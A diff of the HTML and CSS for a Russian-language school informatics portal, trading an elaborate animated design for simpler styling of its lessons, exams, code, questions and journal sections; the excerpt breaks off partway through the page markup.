@@ -1,2103 +1,611 @@
 <!DOCTYPE html>
-<html lang="ru" class="dark">
+<html lang="ru">
 <head>
-  <script>window.location.replace("/tracker.html");</script>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>INFO-LAB | Информатика с Фахраддином Сафаровым</title>
-  <script src="https://cdn.tailwindcss.com"></script>
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&family=Montserrat:wght@800;900&family=Plus+Jakarta+Sans:wght@500;600;700;800&display=swap" rel="stylesheet">
+  <title>INFO-LAB — F. Safarov Portal</title>
   <style>
     :root {
-      --bg-obsidian: #060913;
-      --glass-card: rgba(13, 19, 36, 0.68);
-      --glass-card-hover: rgba(18, 27, 52, 0.78);
+      --bg: #070b14;
+      --panel: #0f172a;
+      --panel-2: #162033;
+      --border: #24324d;
+      --text: #f8fafc;
+      --muted: #94a3b8;
+      --accent: #3b82f6;
+      --accent-2: #ec4899;
+      --success: #22c55e;
     }
 
     * {
       box-sizing: border-box;
+      margin: 0;
+      padding: 0;
     }
 
     html {
       scroll-behavior: smooth;
-      background-color: var(--bg-obsidian);
-      color: #f8fafc;
     }
 
     body {
-      font-family: 'Plus Jakarta Sans', 'Inter', system-ui, sans-serif;
-      background-color: var(--bg-obsidian);
-      color: #f8fafc;
-      overflow-x: hidden;
+      font-family: Inter, system-ui, -apple-system, Arial, sans-serif;
+      background:
+        radial-gradient(circle at 20% 15%, rgba(59, 130, 246, 0.16), transparent 40%),
+        radial-gradient(circle at 80% 20%, rgba(236, 72, 153, 0.12), transparent 38%),
+        var(--bg);
+      color: var(--text);
       min-height: 100vh;
+      line-height: 1.5;
     }
 
-    /* ==================== 1. FIXED FULL-VIEWPORT ANIMATED BACKGROUND ==================== */
-    .fixed-bg-stage {
+    .container {
+      max-width: 1120px;
+      margin: 0 auto;
+      padding: 0 20px;
+    }
+
+    header {
+      border-bottom: 1px solid var(--border);
+      background: rgba(15, 23, 42, 0.88);
+      backdrop-filter: blur(10px);
+      position: sticky;
+      top: 0;
+      z-index: 50;
+    }
+
+    .nav-wrap {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      padding: 14px 0;
+      flex-wrap: wrap;
+    }
+
+    .brand {
+      display: flex;
+      flex-direction: column;
+    }
+
+    .brand-title {
+      font-weight: 800;
+      letter-spacing: 0.08em;
+      font-size: 18px;
+    }
+
+    .brand-sub {
+      font-size: 11px;
+      color: var(--muted);
+      letter-spacing: 0.12em;
+    }
+
+    .nav-links {
+      display: flex;
+      gap: 20px;
+      font-size: 14px;
+      color: var(--muted);
+      flex-wrap: wrap;
+    }
+
+    .nav-links a {
+      color: inherit;
+      text-decoration: none;
+    }
+
+    .nav-links a:hover {
+      color: var(--text);
+    }
+
+    .btn {
+      border: 1px solid var(--border);
+      background: var(--panel-2);
+      color: var(--text);
+      padding: 10px 16px;
+      border-radius: 10px;
+      font-size: 14px;
+      font-weight: 600;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      text-decoration: none;
+      transition: transform 0.12s ease, opacity 0.15s ease;
+    }
+
+    .btn:hover {
+      opacity: 0.94;
+    }
+
+    .btn:active {
+      transform: scale(0.99);
+    }
+
+    .btn-primary {
+      background: linear-gradient(135deg, #2563eb, #4f46e5);
+      border-color: transparent;
+    }
+
+    .btn-pink {
+      background: linear-gradient(135deg, #db2777, #e11d48);
+      border-color: transparent;
+    }
+
+    .hero {
+      padding: 56px 0 36px;
+    }
+
+    .cmd-pill {
+      display: inline-block;
+      background: var(--panel);
+      border: 1px solid var(--border);
+      color: #93c5fd;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 13px;
+      padding: 8px 14px;
+      border-radius: 999px;
+      margin-bottom: 20px;
+    }
+
+    h1 {
+      font-size: clamp(32px, 6vw, 56px);
+      line-height: 1.08;
+      font-weight: 800;
+      margin-bottom: 16px;
+    }
+
+    .hero-desc {
+      max-width: 680px;
+      color: var(--muted);
+      font-size: 16px;
+      margin-bottom: 24px;
+    }
+
+    .hero-actions {
+      display: flex;
+      gap: 12px;
+      flex-wrap: wrap;
+      margin-bottom: 36px;
+    }
+
+    .stats-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(180px, 1fr));
+      gap: 14px;
+      margin-bottom: 44px;
+    }
+
+    .stat-card {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 18px;
+    }
+
+    .stat-num {
+      font-size: 28px;
+      font-weight: 800;
+      margin-bottom: 4px;
+    }
+
+    .stat-label {
+      color: var(--muted);
+      font-size: 13px;
+    }
+
+    .section {
+      padding: 28px 0;
+    }
+
+    .section-title {
+      font-size: 22px;
+      font-weight: 700;
+      margin-bottom: 14px;
+    }
+
+    .card {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 20px;
+      margin-bottom: 16px;
+    }
+
+    .grid-2 {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+      gap: 16px;
+    }
+
+    label {
+      display: block;
+      font-size: 13px;
+      color: var(--muted);
+      margin-top: 6px;
+    }
+
+    input, textarea, select {
+      width: 100%;
+      background: var(--bg);
+      color: var(--text);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 10px 12px;
+      font-size: 14px;
+      margin-top: 6px;
+      margin-bottom: 12px;
+    }
+
+    pre {
+      background: var(--bg);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 14px;
+      overflow-x: auto;
+      font-size: 13px;
+      color: #e2e8f0;
+      margin-top: 8px;
+    }
+
+    .item-meta {
+      color: var(--muted);
+      font-size: 13px;
+      margin: 6px 0 12px;
+    }
+
+    .status-note {
+      color: #86efac;
+      font-size: 13px;
+      margin-top: 10px;
+      min-height: 18px;
+    }
+
+    footer {
+      border-top: 1px solid var(--border);
+      padding: 24px 0;
+      margin-top: 40px;
+      color: var(--muted);
+      font-size: 13px;
+      text-align: center;
+    }
+
+    /* "Robot deyilsən?" Modal */
+    #human-check-modal {
+      display: none;
       position: fixed;
       inset: 0;
-      z-index: 0;
-      pointer-events: none;
-      overflow: hidden;
-      background: radial-gradient(circle at 50% 0%, #0d1633 0%, #060913 68%, #04060d 100%);
-    }
-
-    /* Floating Aurora Orbs */
-    .aurora-orb {
-      position: absolute;
-      border-radius: 9999px;
-      filter: blur(75px);
-      will-change: transform, opacity;
-    }
-
-    .aurora-orb-blue {
-      top: -12%;
-      left: -8%;
-      width: 55vw;
-      height: 55vw;
-      max-width: 780px;
-      max-height: 780px;
-      background: radial-gradient(circle, rgba(29, 78, 216, 0.42) 0%, rgba(37, 99, 235, 0.12) 52%, transparent 74%);
-      animation: floatOrbOne 18s ease-in-out infinite alternate;
-    }
-
-    .aurora-orb-violet {
-      top: 22%;
-      right: -10%;
-      width: 52vw;
-      height: 52vw;
-      max-width: 740px;
-      max-height: 740px;
-      background: radial-gradient(circle, rgba(109, 40, 217, 0.36) 0%, rgba(124, 58, 237, 0.1) 52%, transparent 75%);
-      animation: floatOrbTwo 22s ease-in-out infinite alternate;
-    }
-
-    .aurora-orb-crimson {
-      bottom: -14%;
-      left: 24%;
-      width: 48vw;
-      height: 48vw;
-      max-width: 680px;
-      max-height: 680px;
-      background: radial-gradient(circle, rgba(225, 29, 72, 0.25) 0%, rgba(190, 18, 60, 0.08) 50%, transparent 74%);
-      animation: floatOrbThree 20s ease-in-out infinite alternate;
-    }
-
-    @keyframes floatOrbOne {
-      0% { transform: translate(0, 0) scale(1); }
-      100% { transform: translate(6vw, 5vh) scale(1.12); }
-    }
-
-    @keyframes floatOrbTwo {
-      0% { transform: translate(0, 0) scale(1.05); }
-      100% { transform: translate(-7vw, 8vh) scale(0.94); }
-    }
-
-    @keyframes floatOrbThree {
-      0% { transform: translate(0, 0) scale(1); }
-      100% { transform: translate(5vw, -6vh) scale(1.1); }
-    }
-
-    /* Animated Cyber-Grid */
-    .cyber-grid-layer {
-      position: absolute;
-      inset: -48px;
-      background-image:
-        linear-gradient(rgba(56, 189, 248, 0.045) 1px, transparent 1px),
-        linear-gradient(90deg, rgba(129, 140, 248, 0.045) 1px, transparent 1px);
-      background-size: 48px 48px;
-      animation: driftCyberGrid 28s linear infinite;
-      -webkit-mask-image: radial-gradient(ellipse 90% 85% at 50% 45%, #000 35%, transparent 100%);
-      mask-image: radial-gradient(ellipse 90% 85% at 50% 45%, #000 35%, transparent 100%);
-    }
-
-    @keyframes driftCyberGrid {
-      0% { transform: translate3d(0, 0, 0); }
-      100% { transform: translate3d(48px, 48px, 0); }
-    }
-
-    /* Interactive Neural Network Canvas */
-    #neural-canvas {
-      position: absolute;
-      inset: 0;
-      width: 100%;
-      height: 100%;
-      display: block;
-    }
-
-    /* Persistent Fixed Watermark ("ФАХРАДДИН САФАРОВ") */
-    .fixed-watermark-stage {
-      position: absolute;
-      inset: 0;
-      display: flex;
-      flex-direction: column;
+      z-index: 9999;
+      background: rgba(2, 6, 23, 0.74);
+      backdrop-filter: blur(4px);
       align-items: center;
       justify-content: center;
-      user-select: none;
-      pointer-events: none;
-      will-change: transform;
+      padding: 16px;
     }
 
-    .fixed-watermark-text {
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      text-align: center;
-      font-family: 'Montserrat', sans-serif;
-      font-weight: 900;
-      font-size: clamp(54px, 11.8vw, 178px);
-      line-height: 0.9;
-      letter-spacing: 0.04em;
-      text-transform: uppercase;
-      white-space: nowrap;
-      color: transparent;
-      -webkit-text-stroke: 2px rgba(255, 255, 255, 0.085);
-      animation: watermarkBreathe 8s ease-in-out infinite alternate;
-    }
-
-    @keyframes watermarkBreathe {
-      0% {
-        -webkit-text-stroke-color: rgba(255, 255, 255, 0.075);
-        filter: drop-shadow(0 0 18px rgba(56, 189, 248, 0.05));
-      }
-      100% {
-        -webkit-text-stroke-color: rgba(165, 180, 252, 0.13);
-        filter: drop-shadow(0 0 34px rgba(129, 140, 248, 0.14));
-      }
-    }
-
-    /* ==================== 2. FOREGROUND GLASSMORPHISM ==================== */
-    .foreground-layer {
+    .hc-box {
       position: relative;
-      z-index: 1;
+      width: 100%;
+      max-width: 390px;
+      background: #0f172a;
+      color: #f8fafc;
+      border: 1px solid #334155;
+      border-radius: 14px;
+      padding: 22px;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.55);
     }
 
-    .glass-panel {
-      background: var(--glass-card);
-      backdrop-filter: blur(16px);
-      -webkit-backdrop-filter: blur(16px);
-      border: 1px solid rgba(255, 255, 255, 0.09);
-      box-shadow: 0 22px 48px -18px rgba(0, 0, 0, 0.65);
-    }
-
-    .glass-card {
-      position: relative;
-      background: var(--glass-card);
-      backdrop-filter: blur(16px);
-      -webkit-backdrop-filter: blur(16px);
-      border: 1px solid rgba(255, 255, 255, 0.09);
-      transition: transform 0.25s cubic-bezier(0.22, 1, 0.36, 1), background-color 0.25s ease, border-color 0.25s ease, box-shadow 0.25s ease;
-      overflow: hidden;
-    }
-
-    .glass-card::before {
-      content: '';
+    #close-human-modal {
       position: absolute;
-      inset: 0;
-      border-radius: inherit;
-      padding: 1px;
-      background: radial-gradient(
-        400px circle at var(--mouse-x, 50%) var(--mouse-y, 50%),
-        rgba(56, 189, 248, 0.42),
-        rgba(129, 140, 248, 0.18) 42%,
-        transparent 75%
-      );
-      -webkit-mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
-      -webkit-mask-composite: xor;
-      mask-composite: exclude;
-      pointer-events: none;
-      opacity: 0;
-      transition: opacity 0.3s ease;
-    }
-
-    .glass-card:hover {
-      transform: translateY(-3px);
-      background: var(--glass-card-hover);
-      border-color: rgba(129, 140, 248, 0.35);
-      box-shadow: 0 24px 50px -16px rgba(6, 9, 19, 0.85), 0 0 28px -10px rgba(56, 189, 248, 0.24);
-    }
-
-    .glass-card:hover::before {
-      opacity: 1;
-    }
-
-    /* Typography & Accents */
-    .font-display {
-      font-family: 'Montserrat', sans-serif;
-    }
-
-    .font-mono-code {
-      font-family: 'JetBrains Mono', monospace;
-    }
-
-    .hero-name-gradient {
-      background: linear-gradient(92deg, #38bdf8 0%, #818cf8 48%, #f43f5e 100%);
-      -webkit-background-clip: text;
-      -webkit-text-fill-color: transparent;
-    }
-
-    /* Buttons */
-    .btn-indigo {
-      background: linear-gradient(135deg, #2563eb 0%, #6366f1 55%, #7c3aed 100%);
-      box-shadow: 0 10px 26px -6px rgba(99, 102, 241, 0.55), inset 0 1px 0 rgba(255, 255, 255, 0.22);
-      transition: all 0.2s ease;
-    }
-    .btn-indigo:hover {
-      filter: brightness(1.1);
-      transform: translateY(-1.5px);
-      box-shadow: 0 14px 32px -6px rgba(99, 102, 241, 0.72);
-    }
-
-    .btn-crimson {
-      background: linear-gradient(135deg, #ec4899 0%, #e11d48 55%, #be123c 100%);
-      box-shadow: 0 10px 26px -6px rgba(225, 29, 72, 0.52), inset 0 1px 0 rgba(255, 255, 255, 0.22);
-      transition: all 0.2s ease;
-    }
-    .btn-crimson:hover {
-      filter: brightness(1.1);
-      transform: translateY(-1.5px);
-      box-shadow: 0 14px 32px -6px rgba(225, 29, 72, 0.7);
-    }
-
-    @keyframes blinkCursor {
-      0%, 49% { opacity: 1; }
-      50%, 100% { opacity: 0; }
-    }
-    .terminal-cursor {
-      display: inline-block;
-      width: 9px;
-      height: 16px;
-      background: #38bdf8;
-      box-shadow: 0 0 10px #38bdf8;
-      vertical-align: middle;
-      margin-left: 6px;
-      animation: blinkCursor 1s infinite;
-    }
-
-    /* Custom Scrollbar */
-    ::-webkit-scrollbar {
-      width: 8px;
-      height: 8px;
-    }
-    ::-webkit-scrollbar-track {
-      background: #060913;
-    }
-    ::-webkit-scrollbar-thumb {
+      top: 12px;
+      right: 12px;
+      width: 32px;
+      height: 32px;
+      border-radius: 8px;
+      border: 1px solid #475569;
       background: #1e293b;
-      border-radius: 9999px;
-    }
-    ::-webkit-scrollbar-thumb:hover {
-      background: #334155;
+      color: #f8fafc;
+      font-size: 18px;
+      line-height: 1;
+      cursor: pointer;
     }
   </style>
 </head>
-<body class="relative selection:bg-indigo-500/30 selection:text-cyan-200">
-
-  <!-- ==================== FIXED FULL-VIEWPORT ANIMATED BACKGROUND ==================== -->
-  <div class="fixed-bg-stage" aria-hidden="true">
-    <div class="aurora-orb aurora-orb-blue"></div>
-    <div class="aurora-orb aurora-orb-violet"></div>
-    <div class="aurora-orb aurora-orb-crimson"></div>
-    <div class="cyber-grid-layer"></div>
-    <canvas id="neural-canvas"></canvas>
-
-    <!-- Persistent Watermark Behind Every Scroll Section -->
-    <div id="watermark-parallax" class="fixed-watermark-stage">
-      <div class="fixed-watermark-text">
-        <span>ФАХРАДДИН</span>
-        <span>САФАРОВ</span>
+<body>
+  <header>
+    <div class="container nav-wrap">
+      <div class="brand">
+        <span class="brand-title">INFO-LAB</span>
+        <span class="brand-sub">F. SAFAROV PORTAL</span>
       </div>
-    </div>
-  </div>
 
-  <!-- Toast Notification Container -->
-  <div id="toast-container" class="fixed bottom-5 right-5 z-[100] flex flex-col gap-2.5 max-w-sm w-full px-4 sm:px-0 pointer-events-none"></div>
-
-  <!-- ==================== FOREGROUND LAYER (STICKY HEADER) ==================== -->
-  <header class="foreground-layer sticky top-0 z-40 bg-[#060913]/72 backdrop-blur-xl border-b border-white/[0.08]">
-    <div class="max-w-7xl mx-auto px-4 sm:px-8 h-16 flex items-center justify-between gap-4">
-      <!-- Logo -->
-      <a href="#" class="flex items-center gap-3 group shrink-0">
-        <div class="relative flex items-center justify-center w-8 h-8 rounded-xl bg-gradient-to-br from-cyan-500/20 to-indigo-600/20 border border-cyan-400/35 shadow-[0_0_16px_rgba(56,189,248,0.25)]">
-          <span class="w-3.5 h-3.5 rotate-45 rounded-[3px] border-2 border-cyan-400 bg-cyan-400/25 group-hover:bg-cyan-400 transition"></span>
-        </div>
-        <div class="flex flex-col">
-          <span class="font-display font-black tracking-wider text-base sm:text-lg text-white leading-none">
-            INFO<span class="text-rose-500 mx-0.5">-</span>LAB
-          </span>
-          <span class="text-[10px] font-mono-code text-slate-400 tracking-widest uppercase mt-0.5 hidden sm:block">F. Safarov Portal</span>
-        </div>
-      </a>
-
-      <!-- Desktop Navigation -->
-      <nav class="hidden lg:flex items-center gap-1 bg-white/[0.04] border border-white/[0.08] rounded-full px-2 py-1">
-        <a href="#videos-section" class="px-3.5 py-1.5 rounded-full text-xs font-semibold text-slate-300 hover:text-white hover:bg-white/[0.08] transition">Видео</a>
-        <a href="#exams-section" class="px-3.5 py-1.5 rounded-full text-xs font-semibold text-slate-300 hover:text-white hover:bg-white/[0.08] transition">Экзамены</a>
-        <a href="#sandbox-section" class="px-3.5 py-1.5 rounded-full text-xs font-semibold text-slate-300 hover:text-white hover:bg-white/[0.08] transition">Песочница кода</a>
-        <a href="#questions-section" class="px-3.5 py-1.5 rounded-full text-xs font-semibold text-slate-300 hover:text-white hover:bg-white/[0.08] transition">Вопросы</a>
-        <a href="#journal-section" class="px-3.5 py-1.5 rounded-full text-xs font-semibold text-indigo-200 hover:text-white hover:bg-indigo-500/25 transition inline-flex items-center gap-1.5">
-          <span>Журнал учителя</span>
-          <span id="nav-journal-count" class="px-1.5 py-0.5 rounded-full text-[10px] font-mono-code font-bold bg-indigo-500/30 text-cyan-300 border border-indigo-400/30">0</span>
-        </a>
+      <nav class="nav-links">
+        <a href="#videos">Видео</a>
+        <a href="#exams">Экзамены</a>
+        <a href="#code">Код</a>
+        <a href="#questions">Вопросы</a>
+        <a href="#journal">Журнал (<span id="journal-count">0</span>)</a>
       </nav>
 
-      <!-- Right Auth Slot -->
-      <div id="header-auth-slot" class="flex items-center gap-2.5">
-        <!-- Rendered by JS -->
-      </div>
-    </div>
-
-    <!-- Mobile Sub-Nav -->
-    <div class="flex lg:hidden items-center justify-around py-2 px-2 border-t border-white/[0.06] text-[11px] font-semibold text-slate-300 bg-[#060913]/85">
-      <a href="#videos-section" class="hover:text-cyan-300">Видео</a>
-      <a href="#exams-section" class="hover:text-cyan-300">Экзамены</a>
-      <a href="#sandbox-section" class="hover:text-cyan-300">Код</a>
-      <a href="#questions-section" class="hover:text-cyan-300">Вопросы</a>
-      <a href="#journal-section" class="text-indigo-300 hover:text-white">Журнал (<span id="mobile-journal-count">0</span>)</a>
+      <button id="auth-btn" class="btn btn-primary" type="button">Войти через Gmail</button>
     </div>
   </header>
 
-  <!-- ==================== FOREGROUND MAIN CONTENT ==================== -->
-  <main class="foreground-layer">
+  <main class="container">
+    <section class="hero">
+      <div class="cmd-pill">$ secure_connect --teacher "F. Safarov"</div>
+      <h1>Информатика с Фахраддином Сафаровым</h1>
+      <p class="hero-desc">
+        Видеоуроки, экзамены с таймером, интерактивный код и вопросы к учителю — всё в одном месте.
+      </p>
 
-    <!-- 1. HERO SECTION -->
-    <section class="pt-14 pb-20 sm:pt-20 sm:pb-24">
-      <div class="max-w-7xl mx-auto px-4 sm:px-8">
-        <!-- Terminal Badge -->
-        <div class="inline-flex items-center gap-2 px-4 py-2 rounded-xl bg-[#070b18]/80 backdrop-blur-md border border-cyan-500/30 shadow-[0_0_24px_rgba(56,189,248,0.16)] mb-7">
-          <span class="font-mono-code text-xs sm:text-sm text-cyan-300 tracking-wide">
-            $ secure_connect --teacher "F. Safarov"
-          </span>
-          <span class="terminal-cursor"></span>
+      <div class="hero-actions">
+        <a href="#videos" class="btn btn-primary">▶ Смотреть уроки</a>
+        <a href="#exams" class="btn btn-pink">⏱ К экзаменам</a>
+        <button id="hero-auth-btn" class="btn" type="button">G Войти через Gmail</button>
+      </div>
+
+      <div class="stats-grid">
+        <div class="stat-card">
+          <div id="stat-videos" class="stat-num">0</div>
+          <div class="stat-label">видеоуроков</div>
         </div>
-
-        <!-- Headline -->
-        <h1 class="font-display font-black tracking-tight leading-[1.06] text-4xl sm:text-6xl lg:text-[66px] max-w-4xl">
-          <span class="block text-white">Информатика с</span>
-          <span class="block hero-name-gradient mt-1.5">Фахраддином Сафаровым</span>
-        </h1>
-
-        <!-- Subtitle -->
-        <p class="mt-6 text-base sm:text-lg text-slate-200/90 max-w-2xl leading-relaxed font-normal">
-          Видеоуроки, экзамены с таймером, интерактивный код и вопросы к учителю — всё в одном месте.
-        </p>
-
-        <!-- Primary Action Buttons -->
-        <div class="mt-9 flex flex-wrap items-center gap-3.5 sm:gap-4">
-          <a href="#videos-section" class="btn-indigo px-6 py-3.5 rounded-xl text-sm sm:text-base font-bold text-white inline-flex items-center gap-2.5">
-            <svg class="w-4 h-4" fill="currentColor" viewBox="0 0 20 20"><path d="M6.3 2.841A1.5 1.5 0 004 4.11V15.89a1.5 1.5 0 002.3 1.269l9.344-5.89a1.5 1.5 0 000-2.538L6.3 2.84z"/></svg>
-            <span>Смотреть уроки</span>
-          </a>
-
-          <a href="#exams-section" class="btn-crimson px-6 py-3.5 rounded-xl text-sm sm:text-base font-bold text-white inline-flex items-center gap-2.5">
-            <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2.2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M12 6v6l4 2m6-2a10 10 0 11-20 0 10 10 0 0120 0z"/></svg>
-            <span>К экзаменам</span>
-          </a>
-
-          <button
-            type="button"
-            onclick="openAuthModal()"
-            class="px-5 py-3.5 rounded-xl text-sm sm:text-base font-semibold text-slate-100 hover:text-white bg-white/[0.06] hover:bg-white/[0.12] border border-white/15 backdrop-blur-md transition inline-flex items-center gap-2.5"
-          >
-            <svg class="w-4 h-4" viewBox="0 0 24 24">
-              <path fill="#4285F4" d="M23.745 12.27c0-.7-.06-1.4-.19-2.07H12v4.51h6.6c-.29 1.54-1.14 2.85-2.4 3.72v3.05h3.88c2.27-2.09 3.665-5.17 3.665-9.21z"/>
-              <path fill="#34A853" d="M12 24c3.24 0 5.95-1.08 7.93-2.91l-3.88-3.05c-1.08.72-2.45 1.16-4.05 1.16-3.12 0-5.77-2.11-6.72-4.96H1.29v3.14C3.26 21.3 7.31 24 12 24z"/>
-              <path fill="#FBBC05" d="M5.28 14.24c-.24-.72-.38-1.49-.38-2.24s.14-1.52.38-2.24V6.62H1.29C.47 8.24 0 10.06 0 12s.47 3.76 1.29 5.38l3.99-3.14z"/>
-              <path fill="#EA4335" d="M12 4.75c1.77 0 3.35.61 4.6 1.8l3.42-3.42C17.95 1.19 15.24 0 12 0 7.31 0 3.26 2.7 1.29 6.62l3.99 3.14c.95-2.85 3.6-4.96 6.72-4.96z"/>
-            </svg>
-            <span>Войти через Gmail</span>
-          </button>
+        <div class="stat-card">
+          <div id="stat-exams" class="stat-num">0</div>
+          <div class="stat-label">экзаменов</div>
         </div>
-
-        <!-- Live Telemetry Counters -->
-        <div class="mt-12 inline-grid grid-cols-2 sm:grid-cols-4 gap-y-6 rounded-2xl glass-panel px-6 py-5">
-          <div class="pr-6 sm:pr-8 border-r border-white/10">
-            <div id="stat-videos" class="font-mono-code text-2xl sm:text-3xl font-bold text-white">4</div>
-            <div class="text-xs text-slate-300 mt-1 flex items-center gap-1.5">
-              <span class="w-1.5 h-1.5 rounded-full bg-cyan-400"></span>
-              <span>видеоуроков</span>
-            </div>
-          </div>
-
-          <div class="px-6 sm:px-8 sm:border-r border-white/10">
-            <div id="stat-exams" class="font-mono-code text-2xl sm:text-3xl font-bold text-white">3</div>
-            <div class="text-xs text-slate-300 mt-1 flex items-center gap-1.5">
-              <span class="w-1.5 h-1.5 rounded-full bg-rose-500"></span>
-              <span>экзаменов</span>
-            </div>
-          </div>
-
-          <div class="pr-6 sm:px-8 border-r border-white/10">
-            <div id="stat-questions" class="font-mono-code text-2xl sm:text-3xl font-bold text-white">0</div>
-            <div class="text-xs text-slate-300 mt-1 flex items-center gap-1.5">
-              <span class="w-1.5 h-1.5 rounded-full bg-indigo-400"></span>
-              <span>вопросов</span>
-            </div>
-          </div>
-
-          <div class="pl-6 sm:pl-8">
-            <div id="stat-students" class="font-mono-code text-2xl sm:text-3xl font-bold text-cyan-300">0</div>
-            <div class="text-xs text-slate-300 mt-1 flex items-center gap-1.5">
-              <span class="w-1.5 h-1.5 rounded-full bg-emerald-400"></span>
-              <span>студентов</span>
-            </div>
-          </div>
+        <div class="stat-card">
+          <div id="stat-questions" class="stat-num">0</div>
+          <div class="stat-label">вопросов</div>
         </div>
-
-        <!-- Compact Gmail Registration / Active Student Banner -->
-        <div id="student-gate-banner" class="mt-8 glass-panel rounded-2xl p-4 sm:p-5 flex flex-col lg:flex-row lg:items-center justify-between gap-4">
-          <!-- Populated dynamically by JS -->
+        <div class="stat-card">
+          <div id="stat-students" class="stat-num">0</div>
+          <div class="stat-label">студентов</div>
         </div>
       </div>
     </section>
 
-    <!-- 2. ВИДЕОУРОКИ (VIDEO LESSONS HUB) -->
-    <section id="videos-section" class="max-w-7xl mx-auto px-4 sm:px-8 py-14">
-      <div class="flex flex-col md:flex-row md:items-end justify-between gap-4">
-        <div>
-          <span class="text-xs font-mono-code uppercase tracking-widest text-cyan-400 block mb-1.5">// VIDEO_ARCHIVE</span>
-          <h2 class="font-display text-2xl sm:text-4xl font-extrabold text-white tracking-tight">Видеоуроки</h2>
-          <p class="text-sm text-slate-300 mt-1.5 max-w-2xl">
-            Выберите урок для просмотра во встроенном плеере. После входа через Gmail ваши просмотры автоматически отмечаются в журнале учителя.
-          </p>
-        </div>
-
-        <button
-          type="button"
-          onclick="openAddVideoModal()"
-          class="self-start md:self-auto px-4 py-2.5 rounded-xl text-xs sm:text-sm font-bold text-white bg-white/[0.08] hover:bg-white/[0.14] border border-white/15 backdrop-blur-md transition inline-flex items-center gap-2 shadow-lg"
-        >
-          <span class="w-5 h-5 rounded-lg bg-cyan-500/25 text-cyan-300 flex items-center justify-center font-bold">+</span>
-          <span>Добавить видео</span>
-        </button>
-      </div>
-
-      <!-- Category Filter Pills -->
-      <div id="video-category-pills" class="mt-6 flex flex-wrap items-center gap-2">
-        <!-- Populated by JS -->
-      </div>
-
-      <!-- Video Cards Grid -->
-      <div id="videos-grid" class="mt-6 grid grid-cols-1 md:grid-cols-2 gap-6">
-        <!-- Populated by JS -->
+    <section id="videos" class="section">
+      <h2 class="section-title">Видеоуроки</h2>
+      <div id="videos-list" class="grid-2"></div>
+      <div id="video-player-box" class="card" style="display:none;margin-top:14px;">
+        <strong id="active-video-title"></strong>
+        <p id="active-video-desc" class="item-meta"></p>
       </div>
     </section>
 
-    <!-- 3. ЭКЗАМЕНЫ С ТАЙМЕРОМ (TIMED EXAMS) -->
-    <section id="exams-section" class="max-w-7xl mx-auto px-4 sm:px-8 py-14">
-      <div class="mb-8">
-        <span class="text-xs font-mono-code uppercase tracking-widest text-rose-400 block mb-1.5">// TIMED_EXAMS</span>
-        <h2 class="font-display text-2xl sm:text-4xl font-extrabold text-white tracking-tight">Экзамены с таймером</h2>
-        <p class="text-sm text-slate-300 mt-1.5 max-w-2xl">
-          Проверьте знания на время. По завершении система покажет разбор каждого вопроса и сохранит оценку в журнал преподавателя.
-        </p>
-      </div>
-
-      <div id="exams-grid" class="grid grid-cols-1 md:grid-cols-3 gap-6">
-        <!-- Populated by JS -->
+    <section id="exams" class="section">
+      <h2 class="section-title">Экзамены</h2>
+      <div id="exams-list" class="grid-2"></div>
+      <div id="exam-runner-box" class="card" style="display:none;margin-top:14px;">
+        <strong id="active-exam-title"></strong>
+        <p id="active-exam-info" class="item-meta"></p>
+        <button id="complete-exam-btn" class="btn btn-primary" type="button">Завершить попытку</button>
+        <div id="exam-result-note" class="status-note"></div>
       </div>
     </section>
 
-    <!-- 4. ПЕСОЧНИЦА КОДА (INTERACTIVE CODE SANDBOX) -->
-    <section id="sandbox-section" class="max-w-7xl mx-auto px-4 sm:px-8 py-14">
-      <div class="mb-7">
-        <span class="text-xs font-mono-code uppercase tracking-widest text-indigo-400 block mb-1.5">// INTERACTIVE_CODE_LAB</span>
-        <h2 class="font-display text-2xl sm:text-4xl font-extrabold text-white tracking-tight">Песочница кода</h2>
-        <p class="text-sm text-slate-300 mt-1.5 max-w-2xl">
-          Тренируйте алгоритмическое мышление прямо в браузере: выбирайте учебную задачу, пишите логику и запускайте код мгновенно.
-        </p>
-      </div>
-
-      <div class="glass-panel rounded-2xl overflow-hidden">
-        <!-- Sandbox Toolbar -->
-        <div class="px-5 py-3.5 border-b border-white/10 bg-[#060a16]/75 flex flex-wrap items-center justify-between gap-3">
-          <div class="flex flex-wrap items-center gap-2">
-            <span class="font-mono-code text-xs text-cyan-300 font-semibold mr-2">Шаблоны задач:</span>
-            <button type="button" onclick="loadCodePreset('fibonacci')" class="px-3 py-1.5 rounded-lg bg-white/[0.06] hover:bg-white/[0.12] border border-white/10 text-xs font-semibold text-slate-200 transition">
-              1. Числа Фибоначчи
-            </button>
-            <button type="button" onclick="loadCodePreset('binary')" class="px-3 py-1.5 rounded-lg bg-white/[0.06] hover:bg-white/[0.12] border border-white/10 text-xs font-semibold text-slate-200 transition">
-              2. Перевод в двоичную СС
-            </button>
-            <button type="button" onclick="loadCodePreset('primes')" class="px-3 py-1.5 rounded-lg bg-white/[0.06] hover:bg-white/[0.12] border border-white/10 text-xs font-semibold text-slate-200 transition">
-              3. Поиск простых чисел
-            </button>
-          </div>
-
-          <button type="button" onclick="runSandboxCode()" class="btn-indigo px-5 py-2 rounded-xl text-xs sm:text-sm font-bold text-white inline-flex items-center gap-2">
